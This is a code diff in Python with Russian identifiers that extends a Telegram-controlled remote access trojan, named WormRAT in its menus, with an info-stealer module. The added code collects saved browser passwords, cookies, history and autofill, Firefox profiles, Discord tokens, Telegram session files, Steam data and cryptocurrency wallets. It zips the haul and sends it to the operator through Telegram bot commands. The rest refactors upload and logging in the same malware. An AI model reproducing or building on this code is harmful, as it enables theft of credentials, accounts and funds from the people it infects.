+    return _СЕССИИ_КЭШ
+
+def собрать_все_данные():
+    результат = {
+        "браузеры": {},
+        "firefox": {},
+        "discord_токены": [],
+        "telegram_файлы": [],
+        "steam": {},
+        "кошельки": {},
+    }
+    try:
+        результат["браузеры"] = стиллер_браузеры()
+    except Exception as e:
+        результат["браузеры_ошибка"] = str(e)
+    try:
+        результат["firefox"] = _стиллер_firefox()
+    except Exception as e:
+        результат["firefox_ошибка"] = str(e)
+    try:
+        результат["discord_токены"] = стиллер_discord()
+    except Exception as e:
+        результат["discord_ошибка"] = str(e)
+    try:
+        результат["telegram_файлы"] = стиллер_telegram() or []
+    except Exception as e:
+        результат["telegram_ошибка"] = str(e)
+    try:
+        результат["steam"] = стиллер_steam()
+    except Exception as e:
+        результат["steam_ошибка"] = str(e)
+    try:
+        результат["кошельки"] = стиллер_кошельки()
+    except Exception as e:
+        результат["кошельки_ошибка"] = str(e)
+    return результат
+
+def упаковать_в_zip(данные):
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr(
+            "данные.json",
+            json.dumps(данные, indent=2, ensure_ascii=False).encode("utf-8")
+        )
+        сессии = стиллер_сессии()
+        if сессии:
+            buf2 = io.BytesIO(сессии)
+            with zipfile.ZipFile(buf2, "r") as src:
+                for имя in src.namelist():
+                    try:
+                        zf.writestr(f"сессии/{имя}", src.read(имя))
+                    except Exception:
+                        pass
+    buf.seek(0)
+    return buf.getvalue()
+
+# ============================================================
 # ОБРАБОТКА ТЕКСТА
 # ============================================================
 def обработать_текст(текст):
@@ -1836,11 +2347,100 @@ def обработать_текст(текст):
     if т == "🕶 Стелс":
         tg_отправить("🕶 <b>Стелс</b>", rkb_стелс())
         return
+    if т == "🕵 Стиллер":
+        tg_отправить("🕵 <b>Стиллер</b>\nВыбери, что забрать:", rkb_стиллер())
+        return
     if т == "🔄 Меню":
         tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
         return
     if т == "⬅️ Назад":
         tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
+        return
+
+    # --- стиллер: браузеры ---
+    if т == "🕸 Chromium":
+        данные = стиллер_браузеры()
+        строки = []
+        for браузер, инфо in данные.items():
+            строки.append(f"=== {браузер} ===")
+            строки.append(f"паролей: {len(инфо.get('пароли', []))}")
+            строки.append(f"кук: {len(инфо.get('куки', []))}")
+            строки.append(f"история: {len(инфо.get('история', []))}")
+            строки.append(f"автозаполнение: {len(инфо.get('автозаполнение', []))}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'ничего не найдено')}</pre>", rkb_стиллер())
+        return
+    if т == "🦊 Firefox":
+        данные = _стиллер_firefox()
+        строки = []
+        for профиль, инфо in данные.items():
+            строки.append(f"=== {профиль} ===")
+            строки.append(f"паролей: {len(инфо.get('пароли', []))}")
+            строки.append(f"кук: {len(инфо.get('куки', []))}")
+            строки.append(f"история: {len(инфо.get('история', []))}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'ничего не найдено')}</pre>", rkb_стиллер())
+        return
+    if т == "🍪 Куки":
+        данные = стиллер_браузеры()
+        строки = []
+        for браузер, инфо in данные.items():
+            for к in инфо.get("куки", []):
+                строки.append(f"[{браузер}] {к['домен']} | {к['имя']}={к['значение'][:50]}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'кук нет')}</pre>", rkb_стиллер())
+        return
+    if т == "🔑 Пароли":
+        данные = стиллер_браузеры()
+        строки = []
+        for браузер, инфо in данные.items():
+            for п in инфо.get("пароли", []):
+                строки.append(f"[{браузер}] {п['url']} | {п['логин']} | {п['пароль']}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'паролей нет')}</pre>", rkb_стиллер())
+        return
+    if т == "📜 История":
+        данные = стиллер_браузеры()
+        строки = []
+        for браузер, инфо in данные.items():
+            for и in инфо.get("история", [])[:100]:
+                строки.append(f"[{браузер}] {и['url']}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'истории нет')}</pre>", rkb_стиллер())
+        return
+    if т == "📝 Автозаполнение":
+        данные = стиллер_браузеры()
+        строки = []
+        for браузер, инфо in данные.items():
+            for а in инфо.get("автозаполнение", [])[:100]:
+                строки.append(f"[{браузер}] {а['поле']}: {а['значение'][:50]}")
+        tg_отправить(f"<pre>{html.escape(chr(10).join(строки)[:4000] or 'автозаполнения нет')}</pre>", rkb_стиллер())
+        return
+    if т == "🎮 Discord":
+        токены = стиллер_discord()
+        tg_отправить(f"<pre>{html.escape(chr(10).join(токены)[:4000] or 'токенов нет')}</pre>", rkb_стиллер())
+        return
+    if т == "✈️ Telegram":
+        файлы = стиллер_telegram()
+        if файлы:
+            tg_отправить(f"<pre>{html.escape(chr(10).join(файлы)[:4000])}</pre>", rkb_стиллер())
+        else:
+            tg_отправить("telegram tdata не найден", rkb_стиллер())
+        return
+    if т == "🎮 Steam":
+        данные = стиллер_steam()
+        tg_отправить(f"<pre>{html.escape(json.dumps(данные, ensure_ascii=False, indent=2)[:4000])}</pre>", rkb_стиллер())
+        return
+    if т == "💰 Кошельки":
+        данные = стиллер_кошельки()
+        tg_отправить(f"<pre>{html.escape(json.dumps(данные, ensure_ascii=False, indent=2)[:4000])}</pre>", rkb_стиллер())
+        return
+    if т == "📦 Всё в ZIP":
+        tg_отправить("⏳ Собираю всё...", rkb_стиллер())
+        данные = собрать_все_данные()
+        архив = упаковать_в_zip(данные)
+        tg_отправить_документ(архив, "стиллер.zip", "📦 Всё в ZIP", rkb_стиллер())
+        return
+    if т == "📥 Скачать ZIP":
+        tg_отправить("⏳ Собираю ZIP...", rkb_стиллер())
+        данные = собрать_все_данные()
+        архив = упаковать_в_zip(данные)
+        tg_отправить_документ(архив, "стиллер.zip", "📥 ZIP", rkb_стиллер())
         return
 
     # --- файлы ---
@@ -2059,7 +2659,7 @@ def обработать_текст(текст):
         tg_отправить(f"<pre>{html.escape(ipconfig())}</pre>", rkb_сеть())
         return
     if т == "Браузеры":
-        tg_отправить(f"<pre>{html.escape(браузеры())}</pre>", rkb_сеть())
+        tg_отправить(f"<pre>{html.escape(json.dumps(стиллер_браузеры(), ensure_ascii=False)[:4000])}</pre>", rkb_сеть())
         return
     if т == "Программы":
         tg_отправить(f"<pre>{html.escape(установленные_программы())}</pre>", rkb_сеть())
@@ -2248,8 +2848,9 @@ def обработать_текст(текст):
         tg_отправить("⬆️ Теперь отправь файл (документ):", rkb_файлы())
         return
     if ожидание == "upload_file":
-        СОСТОЯНИЕ["ожидание"] = "upload_file"
-        tg_отправить("⬆️ Жду файл (документ), не текст.", rkb_файлы())
+        СОСТОЯНИЕ["ожидание"] = None
+        СОСТОЯНИЕ["путь_загрузки"] = None
+        tg_отправить("❌ Отменено. Жду файл только через «⬆️ Загрузить».", rkb_файлы())
         return
     if ожидание == "upload_run":
         СОСТОЯНИЕ["ожидание"] = "upload_run"
@@ -2420,7 +3021,9 @@ def обработать_документ(doc):
         tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_файлы())
         return
 
-    цель = СОСТОЯНИЕ.get("путь_загрузки") or "C:\\Users\\Public\\uploaded.bin"
+    цель = СОСТОЯНИЕ.get("путь_загрузки")
+    if not цель:
+        цель = os.path.join(папка_загрузок(), имя)
     res = загрузить_файл(цель, данные)
     СОСТОЯНИЕ["путь_загрузки"] = None
     СОСТОЯНИЕ["ожидание"] = None
@@ -2429,19 +3032,19 @@ def обработать_документ(doc):
 # ============================================================
 # ОПРОС TELEGRAM
 # ============================================================
-_ПАПКА_ДАННЫХ = _папка_данных()
-_ФАЙЛ_OFFSET = os.path.join(_ПАПКА_ДАННЫХ, "worm_offset.txt")
+def _файл_offset():
+    return os.path.join(_папка_данных(), "worm_offset.txt")
 
 def _загрузить_offset():
     try:
-        with open(_ФАЙЛ_OFFSET, "r", encoding="utf-8") as f:
+        with open(_файл_offset(), "r", encoding="utf-8") as f:
             return int(f.read().strip())
     except Exception:
         return 0
 
 def _сохранить_offset(offset):
     try:
-        with open(_ФАЙЛ_OFFSET, "w", encoding="utf-8") as f:
+        with open(_файл_offset(), "w", encoding="utf-8") as f:
             f.write(str(offset))
     except Exception:
         pass
@@ -2472,7 +3075,7 @@ def цикл_опроса():
                         try:
                             обработать_документ(msg["document"])
                         except Exception as e:
-                            print("[!] документ:", e)
+                            лог(f"документ: {e}")
                         continue
                     if "audio" in msg:
                         a = msg["audio"]
@@ -2493,7 +3096,7 @@ def цикл_опроса():
                         try:
                             обработать_документ(a)
                         except Exception as e:
-                            print("[!] аудио:", e)
+                            лог(f"аудио: {e}")
                         continue
                     if "voice" in msg:
                         v = msg["voice"]
@@ -2501,7 +3104,7 @@ def цикл_опроса():
                         try:
                             обработать_документ(v)
                         except Exception as e:
-                            print("[!] голосовое:", e)
+                            лог(f"голосовое: {e}")
                         continue
                     текст = msg.get("text", "")
                     if текст == "/start":
@@ -2510,9 +3113,9 @@ def цикл_опроса():
                         try:
                             обработать_текст(текст)
                         except Exception as e:
-                            print("[!] текст:", e)
+                            лог(f"текст: {e}")
         except Exception as e:
-            print("[!] опрос:", e)
+            лог(f"опрос: {e}")
             time.sleep(3)
 
 # ============================================================
